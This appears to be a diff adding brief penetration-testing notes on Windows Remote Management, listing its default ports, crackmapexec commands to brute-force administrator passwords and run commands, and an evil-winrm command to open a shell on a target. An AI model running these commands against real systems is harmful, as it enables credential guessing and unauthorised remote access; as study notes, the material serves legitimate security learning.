@@ -1,0 +1,10 @@
+Default port is TCP-5985 and 5986 (HTTPS) 
+
+We can use crackmapexec to get credentials 
+  crackmapexec winrm <Target IP> -u administrator -p <password file path>
+  crackmapexec winrm <Target IP> -u administrator -p <password > -x "commnad" 
+
+
+We can use evil-winrm to shell for the target device. 
+  evil-winrm.rb -u <username> -p '<Password>' -i <Target IP>
+
